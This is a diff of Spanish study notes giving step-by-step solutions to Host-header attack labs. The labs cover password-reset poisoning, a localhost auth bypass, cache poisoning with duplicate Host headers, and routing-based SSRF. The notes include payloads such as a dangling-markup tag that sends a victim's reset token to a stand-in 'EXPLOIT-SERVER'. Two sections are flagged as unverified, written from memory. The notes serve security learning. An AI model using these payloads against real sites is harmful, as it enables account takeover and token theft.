@@ -26,7 +26,12 @@ Reset poisoning básico → bypass de auth (Host confiado) → cache poisoning p
 
 > [!example]- Solución
 > **Aísla:** reset poisoning → [[Host header - password reset poisoning]]
-> El link de reset usa el `Host`. Pedir reset de carlos con `Host: EXPLOIT-SERVER` → el token de carlos llega al log del exploit server; usarlo.
+>
+> 1. El email de reset arma el link con el `Host` de la request que lo pide.
+> 2. Lanzo "forgot password" de carlos pero cambio `Host: EXPLOIT-SERVER`.
+> 3. El mail de carlos lleva un link apuntando a mi exploit server; cuando lo abre, su **token** aparece en mi access log.
+> 4. Uso ese token en el reset real (`/forgot-password?temp-forgot-password-token=<token>`).
+> 5. **Confirma:** seteo el password de carlos y entro.
 
 ^reset-basico
 
@@ -34,7 +39,11 @@ Reset poisoning básico → bypass de auth (Host confiado) → cache poisoning p
 
 > [!example]- Solución
 > **Aísla:** bypass de auth → [[Host header - bypass de acceso]]
-> `/admin` solo accesible "desde localhost". Enviar `Host: localhost` → el back lo trata como interno.
+>
+> 1. `/admin` solo se sirve "desde localhost": el back decide por el `Host`.
+> 2. Cambio `Host: localhost`.
+> 3. El back lo trata como petición interna y sirve el panel.
+> 4. **Confirma:** `/admin` accesible; borro a carlos.
 
 ^auth-bypass
 
@@ -42,7 +51,11 @@ Reset poisoning básico → bypass de auth (Host confiado) → cache poisoning p
 
 > [!example]- Solución
 > **Aísla:** cache poisoning → [[Web cache poisoning - por Host]]
-> Duplicar el header `Host`: el cache usa uno y el back otro. Inyectar un `Host` malicioso que se refleja en un `<script src>` absoluto y queda cacheado.
+>
+> 1. Mando dos cabeceras `Host`: el cache usa una para la clave y el back la otra para armar un `<script src>` absoluto.
+> 2. Pongo el segundo `Host` a mi exploit server: la respuesta cacheada referencia mi JS.
+> 3. **Payload:** request con `Host: TARGET` y un segundo `Host: EXPLOIT-SERVER`; repetir hasta que la cache guarde la variante envenenada.
+> 4. **Confirma:** las víctimas que piden la home cargan mi script (`alert`/exfil).
 
 ^cache-ambiguo
 
@@ -50,7 +63,11 @@ Reset poisoning básico → bypass de auth (Host confiado) → cache poisoning p
 
 > [!example]- Solución
 > **Aísla:** SSRF por routing → [[Host header - routing SSRF]]
-> El front rutea según el `Host`. Ponerlo a `192.168.0.X` (barrer con Intruder) para alcanzar el panel admin interno.
+>
+> 1. El front-end **rutea** hacia el back según el `Host`: si lo apunto a una IP interna, el front me conecta ahí.
+> 2. Barro el rango interno con Intruder sobre `Host: 192.168.0.§X§`.
+> 3. La IP que devuelve algo distinto aloja el panel admin; cargo `/admin` con ese `Host`.
+> 4. **Confirma:** borro a carlos en el admin interno.
 
 ^routing-ssrf
 
@@ -58,7 +75,11 @@ Reset poisoning básico → bypass de auth (Host confiado) → cache poisoning p
 
 > [!example]- Solución
 > **Aísla:** [[Host header - routing SSRF]]
-> El front rutea por la URL absoluta de la request line pero valida el `Host`. `GET https://TARGET/ HTTP/1.1` con `Host: 192.168.0.X` → el ruteo va al interno.
+>
+> 1. Acá el `Host` se valida, pero el front **rutea por la URL absoluta** de la request line, que no se valida igual.
+> 2. Pongo una URL absoluta en la línea de request y dejo el `Host` legítimo para pasar la validación, pero el ruteo sigue la URL absoluta al interno.
+> 3. **Payload:** `GET https://192.168.0.X/admin HTTP/1.1` con `Host: TARGET`.
+> 4. **Confirma:** acceso al admin interno; borro a carlos.
 
 ^ssrf-parsing
 
@@ -66,7 +87,11 @@ Reset poisoning básico → bypass de auth (Host confiado) → cache poisoning p
 
 > [!warning] Pasos de memoria — verificar contra el lab (expert)
 > **Aísla:** estado de conexión → [[Host header - routing SSRF]]
-> El server valida el `Host` solo en la primera request de la conexión y reutiliza la decisión. Enviar dos requests en la misma conexión: la 1ª con Host válido, la 2ª con el Host interno malicioso. Requiere HTTP/1.1 keep-alive y desactivar normalización en Repeater.
+>
+> 1. El server valida el `Host` **solo en la primera** request de una conexión keep-alive y reutiliza esa decisión para las siguientes.
+> 2. En Repeater mando dos requests en la **misma conexión** (tab group, "Send group in sequence over single connection"): la 1ª con `Host` válido, la 2ª con el `Host` interno malicioso.
+> 3. Desactivo la normalización de Repeater para que no toque las cabeceras.
+> 4. **Confirma:** la 2ª request alcanza el interno. Verificar la config de conexión única contra el lab vivo.
 
 ^connection-state
 
@@ -74,7 +99,10 @@ Reset poisoning básico → bypass de auth (Host confiado) → cache poisoning p
 
 > [!warning] Pasos de memoria — verificar contra el lab
 > **Aísla:** [[Host header - password reset poisoning]] + [[XSS - dangling markup injection]]
-> Inyectar en el `Host`/campo reflejado del email de reset un markup colgante que exfiltre el contenido del correo (incluido el token) a Collaborator.
+>
+> 1. El email de reset refleja un campo (p. ej. el `Host`/nombre) en el cuerpo HTML. No controlo el link entero, pero puedo inyectar **markup colgante**.
+> 2. Inyecto algo como `"><img src='http://EXPLOIT-SERVER?` que deja un atributo abierto: el cliente de correo manda a mi server todo lo que sigue, incluido el token del link.
+> 3. **Confirma:** el token de carlos llega a mi exploit server; lo uso para resetear. Verificar el campo reflejado exacto contra el lab vivo.
 
 ^reset-dangling
 
